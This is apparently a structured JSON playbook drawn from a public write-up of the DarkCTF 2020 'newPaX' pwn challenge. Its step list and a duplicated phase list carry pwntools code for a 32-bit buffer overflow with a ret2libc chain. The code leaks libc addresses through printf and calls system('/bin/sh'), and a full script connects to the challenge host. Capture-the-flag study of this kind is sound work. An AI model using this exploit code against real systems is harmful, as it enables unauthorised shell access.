@@ -1,0 +1,264 @@
+{
+  "id": "apoirrier-ctfs-writeups-newpax-cdd776b",
+  "technique_id": "TECH-70D60F7B36423B81",
+  "name": "newPaX",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "DarkCTF 2020",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https",
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "By dissassembling the binary with Ghidra, we obtain the following vulnerable function: This is an easy buffer overflow. Let's quickly check security: NX enabled, so we cannot provide our own shellcode. However there is no canary (so we can directly jump where we want to) and no PIE will just make our exploit easier. A quick check with ROPgadget tells us there is not enough code in the binary to create a ROP chain. Therefore we'll resort to a ret2lib attack.",
+  "concept": "Reproduce the documented solution for newPaX and recover the flag.",
+  "objective": "Reproduce the documented solution for newPaX and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Jump where we want",
+    "Disclose addresses of functions",
+    "Which libc?",
+    "Final exploitation"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "apoirrier/CTFs-writeups",
+    "url": "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/DarkCTF2020/Pwn/newPaX.md",
+    "author": "apoirrier",
+    "license": "not stated",
+    "path": "DarkCTF2020/Pwn/newPaX.md",
+    "commit": "ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc",
+    "retrieved_at": "2026-11-23T21:43:56.472158+00:00",
+    "content_sha256": "7c06d3b1400891b038cedbb756bc0bb3387a00c1591f6038b18f0c397ed38946",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "bd151b313d32cdff6242d06311978e403703066fe42399cd9bd0d5bb7eca88d8",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 5,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/DarkCTF2020/Pwn/newPaX.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/DarkCTF2020/Pwn/newPaX.md"
+  ],
+  "source_repository": "apoirrier/CTFs-writeups",
+  "author": "apoirrier",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:56.472216+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "newPaX",
+      "buffer_overflow",
+      "DarkCTF 2020"
+    ],
+    "services": [
+      "https",
+      "ssh"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "jump-where-we-want",
+      "phase": "analysis",
+      "title": "Jump where we want",
+      "action": "The first thing we need is to find the offset before we can put our jump address. I do this quite manually, using gdb. Python script's relevant portion: Therefore we know the jump address is to be placed instead of 3333. We define OFFSET = b'a'*52.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh.sendline('a'*44 + '111122223333444455556666')\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Disclose addresses of functions",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disclose-addresses-of-functions",
+      "phase": "analysis",
+      "title": "Disclose addresses of functions",
+      "action": "Next, we want to disclose the address of libc functions when loaded. This will first allow us to find the library used, and second to call system to open a shell. Here we are on a 32-bit system. Functions parameters are pushed on the stack, so we can put the addresses we want directly on the stack. The exploit works as follow: 1) put the PLT address of the function we want to get on the stack 2) jump to printf function 3) jump back to vuln to try again.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "elf = ELF(local_bin)\n\nlibc = \"\"\nPRINTF_PLT = elf.plt['printf']\nVULN_PLT = elf.symbols['vuln']\n\ndef get_addr(func_name):\n    FUNC_GOT = elf.got[func_name]\n    log.info(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p32(PRINTF_PLT) + p32(VULN_PLT) + p32(FUNC_GOT)\n    sh.sendline(payload)\n    \n    recv = sh.read(4)\n    leak = unpack(recv)\n    log.info(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        log.info(\"libc base @ %s\" % hex(libc.address))\n    \n    return hex(leak)\n\nget_addr(\"printf\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Which libc?",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "which-libc",
+      "phase": "analysis",
+      "title": "Which libc?",
+      "action": "With the above function, we can disclose the addresses of functions. Using the libc search database, we can find the correct version of the library used and download it. In our case:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "libc = ELF(\"./libc6-i386_2.27-3ubuntu1.2_amd64.so\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Final exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploitation",
+      "phase": "exploitation",
+      "title": "Final exploitation",
+      "action": "Now that we know which lib is used, we can open our shell. The idea: put the /bin/sh string on the stack, then call system. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "BINSH = next(libc.search(\"/bin/sh\".encode()))\nSYSTEM = libc.sym[\"system\"]\nEXIT = libc.sym[\"exit\"]\n\npayload = OFFSET + p32(SYSTEM) + p32(EXIT) + p32(BINSH)\n\nsh.sendline(payload)\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Full script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "full-script",
+      "phase": "analysis",
+      "title": "Full script",
+      "action": "Perform the documented Full script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nLOCAL = True\nlocal_bin = './newPaX'\nGDB = True\n\nelf = ELF(local_bin)\nrop = ROP(elf)\n\nif LOCAL:\n    s = ssh(host=\"2019shell1.picoctf.com\", user=\"RugessNome\")\n    if GDB:\n        sh = s.run(\"gdb \" + local_bin, True)\n        print(sh.recvuntil(\"(gdb)\").decode())\n        sh.sendline(\"b exit\")\n        print(sh.recvuntil(\"(gdb)\").decode())\n        sh.sendline(\"r\")\n        print(sh.recvuntil(\"PaX\").decode())\n        \n    else:\n        sh = s.run(local_bin)\n    libc = \"\" # ELF(\"/lib/x86_64-linux-gnu/libc-2.31.so\")\nelse:\n    sh = remote('newpax.darkarmy.xyz', 5001)\n    libc = ELF(\"./libc6-i386_2.27-3ubuntu1.2_amd64.so\")\n\nOFFSET = b'a'*52\n\n# gadgets\nPRINTF_PLT = elf.plt['printf']\nVULN_PLT = elf.symbols['vuln']\nRET = (rop.find_gadget(['ret']))[0]\n\nlog.info(\"Main start: \" + hex(VULN_PLT))\nlog.info(\"Puts plt: \" + hex(PRINTF_PLT))\n\ndef get_addr(func_name):\n    FUNC_GOT = elf.got[func_name]\n    log.info(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p32(PRINTF_PLT) + p32(VULN_PLT) + p32(FUNC_GOT)\n    sh.sendline(payload)\n    \n    recv = sh.read(4)\n    leak = unpack(recv)\n    log.info(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        log.info(\"libc base @ %s\" % hex(libc.address))\n    \n    return hex(leak)\n\nget_addr(\"printf\")\n\nif libc == \"\":\n    exit()\n\nBINSH = next(libc.search(\"/bin/sh\".encode())) #Verify with find /bin/sh\nSYSTEM = libc.sym[\"system\"]\nEXIT = libc.sym[\"exit\"]\n\nlog.info(\"bin/sh %s \" % hex(BINSH))\nlog.info(\"system %s \" % hex(SYSTEM))\nlog.info(\"exit %s \" % hex(EXIT))\n\nlog.info(\"puts %s \" % hex(libc.sym[\"puts\"]))\n\npayload = OFFSET + p32(SYSTEM) + p32(EXIT) + p32(BINSH)\n\nif LOCAL and GDB:\n    print(sh.recvuntil(\"(gdb)\").decode())\n    sh.sendline(\"b system\")\n    print(sh.recvuntil(\"(gdb)\").decode())\n    sh.sendline(\"c\")\n\nsh.sendline(payload)\n\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "jump-where-we-want",
+      "phase": "analysis",
+      "title": "Jump where we want",
+      "action": "The first thing we need is to find the offset before we can put our jump address. I do this quite manually, using gdb. Python script's relevant portion: Therefore we know the jump address is to be placed instead of 3333. We define OFFSET = b'a'*52.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh.sendline('a'*44 + '111122223333444455556666')\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Disclose addresses of functions",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disclose-addresses-of-functions",
+      "phase": "analysis",
+      "title": "Disclose addresses of functions",
+      "action": "Next, we want to disclose the address of libc functions when loaded. This will first allow us to find the library used, and second to call system to open a shell. Here we are on a 32-bit system. Functions parameters are pushed on the stack, so we can put the addresses we want directly on the stack. The exploit works as follow: 1) put the PLT address of the function we want to get on the stack 2) jump to printf function 3) jump back to vuln to try again.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "elf = ELF(local_bin)\n\nlibc = \"\"\nPRINTF_PLT = elf.plt['printf']\nVULN_PLT = elf.symbols['vuln']\n\ndef get_addr(func_name):\n    FUNC_GOT = elf.got[func_name]\n    log.info(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p32(PRINTF_PLT) + p32(VULN_PLT) + p32(FUNC_GOT)\n    sh.sendline(payload)\n    \n    recv = sh.read(4)\n    leak = unpack(recv)\n    log.info(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        log.info(\"libc base @ %s\" % hex(libc.address))\n    \n    return hex(leak)\n\nget_addr(\"printf\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Which libc?",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "which-libc",
+      "phase": "analysis",
+      "title": "Which libc?",
+      "action": "With the above function, we can disclose the addresses of functions. Using the libc search database, we can find the correct version of the library used and download it. In our case:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "libc = ELF(\"./libc6-i386_2.27-3ubuntu1.2_amd64.so\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Final exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploitation",
+      "phase": "exploitation",
+      "title": "Final exploitation",
+      "action": "Now that we know which lib is used, we can open our shell. The idea: put the /bin/sh string on the stack, then call system. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "BINSH = next(libc.search(\"/bin/sh\".encode()))\nSYSTEM = libc.sym[\"system\"]\nEXIT = libc.sym[\"exit\"]\n\npayload = OFFSET + p32(SYSTEM) + p32(EXIT) + p32(BINSH)\n\nsh.sendline(payload)\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Full script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "full-script",
+      "phase": "analysis",
+      "title": "Full script",
+      "action": "Perform the documented Full script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nLOCAL = True\nlocal_bin = './newPaX'\nGDB = True\n\nelf = ELF(local_bin)\nrop = ROP(elf)\n\nif LOCAL:\n    s = ssh(host=\"2019shell1.picoctf.com\", user=\"RugessNome\")\n    if GDB:\n        sh = s.run(\"gdb \" + local_bin, True)\n        print(sh.recvuntil(\"(gdb)\").decode())\n        sh.sendline(\"b exit\")\n        print(sh.recvuntil(\"(gdb)\").decode())\n        sh.sendline(\"r\")\n        print(sh.recvuntil(\"PaX\").decode())\n        \n    else:\n        sh = s.run(local_bin)\n    libc = \"\" # ELF(\"/lib/x86_64-linux-gnu/libc-2.31.so\")\nelse:\n    sh = remote('newpax.darkarmy.xyz', 5001)\n    libc = ELF(\"./libc6-i386_2.27-3ubuntu1.2_amd64.so\")\n\nOFFSET = b'a'*52\n\n# gadgets\nPRINTF_PLT = elf.plt['printf']\nVULN_PLT = elf.symbols['vuln']\nRET = (rop.find_gadget(['ret']))[0]\n\nlog.info(\"Main start: \" + hex(VULN_PLT))\nlog.info(\"Puts plt: \" + hex(PRINTF_PLT))\n\ndef get_addr(func_name):\n    FUNC_GOT = elf.got[func_name]\n    log.info(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p32(PRINTF_PLT) + p32(VULN_PLT) + p32(FUNC_GOT)\n    sh.sendline(payload)\n    \n    recv = sh.read(4)\n    leak = unpack(recv)\n    log.info(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        log.info(\"libc base @ %s\" % hex(libc.address))\n    \n    return hex(leak)\n\nget_addr(\"printf\")\n\nif libc == \"\":\n    exit()\n\nBINSH = next(libc.search(\"/bin/sh\".encode())) #Verify with find /bin/sh\nSYSTEM = libc.sym[\"system\"]\nEXIT = libc.sym[\"exit\"]\n\nlog.info(\"bin/sh %s \" % hex(BINSH))\nlog.info(\"system %s \" % hex(SYSTEM))\nlog.info(\"exit %s \" % hex(EXIT))\n\nlog.info(\"puts %s \" % hex(libc.sym[\"puts\"]))\n\npayload = OFFSET + p32(SYSTEM) + p32(EXIT) + p32(BINSH)\n\nif LOCAL and GDB:\n    print(sh.recvuntil(\"(gdb)\").decode())\n    sh.sendline(\"b system\")\n    print(sh.recvuntil(\"(gdb)\").decode())\n    sh.sendline(\"c\")\n\nsh.sendline(payload)\n\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:56.481471+00:00",
+  "updated_at": "2026-11-26T14:18:07.027555+00:00"
+}
